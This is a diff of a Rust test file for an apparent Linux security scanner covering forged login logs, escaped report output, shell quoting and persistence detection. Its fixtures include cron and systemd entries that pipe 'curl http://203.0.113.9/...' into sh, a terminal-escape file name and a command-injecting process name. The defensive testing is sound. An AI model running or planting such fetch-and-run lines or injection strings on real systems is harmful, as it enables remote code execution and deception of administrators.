@@ -1,5 +1,5 @@
-//! What another program writes must not pose as something else: log lines, names in reports and
-//! commands to copy, a program named after another one, a service in a folder nobody looks in.
+//! What another program writes must not pass for something else: log lines, names in reports and
+//! commands to copy, a program named after another one, a service in a folder nobody checks.
 
 use scanner::baseline::{self, Baseline, ListenerKey};
 use scanner::display;
@@ -33,18 +33,18 @@ fn entry(tag: &str, uid: u32, exe: &str, unit: &str) -> Entry {
 fn only_the_programs_that_log_logins_are_believed() {
     // sshd runs as root; so do useradd and the login screens
     assert!(from_real_source(&entry("sshd-session", 0, "/usr/lib/openssh/sshd-session", "ssh.service")));
-    // logger, and a copy of it named sshd, run by a person
+    // logger, and a copy of it named sshd, run by a user
     assert!(!from_real_source(&entry("sshd", 1000, "/usr/bin/logger", "")));
     assert!(!from_real_source(&entry("sshd", 1000, "/tmp/sshd", "")));
     assert!(!from_real_source(&entry("sshd", 1000, "", "")), "a program that had already exited");
     assert!(!from_real_source(&Entry { uid: None, ..entry("sshd", 0, "", "") }));
-    // programs that log as the person, only under their own name
+    // programs that log as the user, only under their own name
     assert!(from_real_source(&entry("sudo", 1000, "/usr/bin/sudo", "")));
     assert!(from_real_source(&entry("su", 1000, "/usr/bin/su", "")));
     assert!(!from_real_source(&entry("sshd", 1000, "/usr/bin/sudo", "")));
     assert!(!from_real_source(&entry("useradd", 1000, "/usr/bin/su", "")));
     assert!(!from_real_source(&entry("sudo", 1000, "/home/anna/bin/sudo", "")));
-    // polkit is known by its service, which a person cannot start
+    // polkit is recognised by its service, which a user cannot start
     assert!(from_real_source(&entry("polkitd", 990, "/usr/lib/polkit-1/polkitd", "polkit.service")));
     assert!(!from_real_source(&entry("polkitd", 1000, "/usr/lib/polkit-1/polkitd", "user@1000.service")));
     let locker = format!("/usr/lib/{}-linux-gnu/libexec/kscreenlocker_greet", std::env::consts::ARCH);
@@ -57,7 +57,7 @@ fn only_the_programs_that_log_logins_are_believed() {
     assert!(!from_real_source(&entry("sshd", 1000, &locker, "")));
     assert!(!from_real_source(&entry("swaylock", 1000, "/home/anna/swaylock", "")));
     assert!(!from_real_source(&entry("kscreenlocker_greet", 1000, "/usr/lib/a/b/libexec/kscreenlocker_greet", "")));
-    // each group is asked for by the journal's own fields, so a flood cannot push it out
+    // each group is queried by the journal's own fields, so a flood cannot push it out
     let asked = queries();
     assert!(asked.iter().all(|(_, m)| m
         .iter()
@@ -72,7 +72,7 @@ fn journal_entries_become_log_lines() {
     let event = parse_line(&line).expect("event");
     assert_eq!(event.kind, Kind::SshAccepted { method: "publickey".into() });
     assert_eq!((event.user.as_str(), event.source.as_str()), ("anna", "192.0.2.4"));
-    // text that is not printable comes as bytes; several lines stay one message
+    // non-printable text comes as bytes; several lines stay one message
     let json =
         r#"{"__REALTIME_TIMESTAMP":"1767000000000000","SYSLOG_IDENTIFIER":"sudo","MESSAGE":[97,10,98],"_UID":"1000"}"#;
     let line = to_line(&parse_entry(json).expect("entry"));
@@ -110,7 +110,7 @@ fn findings_from_auth_log_say_they_can_be_forged() {
     assert!(report.notes.iter().any(|n| n.contains("can be forged")));
 }
 
-/// A file name that erases lines, ends bracketed paste and reads backwards.
+/// A file name that erases lines, ends bracketed paste mode and reads backwards.
 const SLY: &str = "x\u{1b}[1A\u{1b}[2K\u{1b}[201~\u{202e}gpj.sh\r\u{9b}\u{7f}";
 
 #[test]
@@ -131,12 +131,12 @@ fn hidden_characters_are_written_out_everywhere_a_person_reads() {
         assert!(clean(&shown), "{shown:?}");
         assert!(shown.contains("\\x1b"), "{shown}");
     }
-    // JSON keeps the data as it is, only written so that "cat" shows it
+    // the JSON keeps the data as it is, only escaped so that `cat` shows it safely
     let json = report.to_json().expect("json");
     assert!(clean(&json), "{json:?}");
     let back: Report = serde_json::from_str(&json).expect("parse");
     assert_eq!(back.findings, report.findings);
-    // a scan itself hands on findings that are already safe to copy
+    // a scan already returns findings that are safe to copy
     let dir = tempfile::tempdir().expect("tempdir");
     write(dir.path(), "/etc/cron.d/job", "* * * * * root curl http://203.0.113.9/\u{1b}[2K | sh\n");
     let report = scan(dir.path(), ModuleId::Persistence);
@@ -164,7 +164,7 @@ fn quoted_names_reach_the_shell_as_they_are_and_run_nothing() {
         let quoted = shq(name);
         assert!(!quoted.chars().any(display::is_hidden), "{quoted:?}");
         let plain = !name.chars().any(display::is_hidden);
-        // bash reads every form; dash and fish read the single-quoted one
+        // bash parses every form; dash and fish parse the single-quoted one
         for shell in ["/usr/bin/bash", "/bin/dash", "/usr/bin/fish"] {
             if !Path::new(shell).exists() || !plain && shell != "/usr/bin/bash" {
                 continue;
@@ -222,19 +222,19 @@ fn a_program_is_known_by_its_path_not_its_name() {
         new_ports(&then, listener(41000, "kdeconnectd", "/usr/bin/kdeconnectd (deleted)")).is_empty(),
         "upgraded while running"
     );
-    // a back door of the same name
+    // a backdoor with the same name
     let found = new_ports(&then, listener(41000, "kdeconnectd", "/home/anna/.cache/kdeconnectd"));
     assert_eq!(found.len(), 1);
     assert!(found[0].evidence.contains("/home/anna/.cache/kdeconnectd"));
-    // an AppImage is mounted somewhere new at every start
+    // an AppImage is mounted at a new place at every start
     let image = Baseline::from_report(&with_listeners(vec![listener(40000, "app", "/tmp/.mount_appAbC/usr/bin/app")]));
     assert!(new_ports(&image, listener(41000, "app", "/tmp/.mount_appXyZ/usr/bin/app")).is_empty());
-    // an older baseline only has names: believed for installed programs only
+    // an older baseline only has names: trusted for installed programs only
     let mut old = then.clone();
     old.listeners[0].exe = String::new();
     assert!(new_ports(&old, listener(41000, "kdeconnectd", real)).is_empty());
     assert_eq!(new_ports(&old, listener(41000, "kdeconnectd", "/home/anna/kdeconnectd")).len(), 1);
-    // the command to copy cannot run what the name says
+    // the command to copy cannot run what the name contains
     let sly = new_ports(&then, listener(80, "';id;'", "/tmp/x"));
     assert_eq!(sly[0].verify, [format!("ss -tulpn | grep -F -- {}", shq("';id;'"))]);
 }
@@ -284,7 +284,7 @@ fn services_in_every_folder_systemd_reads() {
         "/home/anna/.config/systemd/user.control/dbus.service.d/50-x.conf",
         "[Service]\nExecStartPre=/bin/sh -c 'curl http://203.0.113.9/y | sh'\n",
     );
-    // a service linked in until logout
+    // a service linked until logout
     write(root, "/home/anna/.cache/linked.service", "[Service]\nExecStart=/usr/bin/true\n");
     std::os::unix::fs::symlink(
         "/home/anna/.cache/linked.service",
@@ -306,7 +306,7 @@ fn services_in_every_folder_systemd_reads() {
         .iter()
         .any(|f| f.rule == "PERS-SYSTEMD-DROPIN" && f.evidence.contains("user.control/dbus.service.d")));
     assert!(reported("until logout: linked.service"));
-    // what is gone after logout stays out of the baseline; the rest goes in
+    // what is gone after logout stays out of the baseline; the rest is recorded
     let files = &report.inventory.persistence_files;
     assert!(
         !files.keys().any(|f| f.starts_with("/run/user/") || f.starts_with("/run/systemd/system.control")),
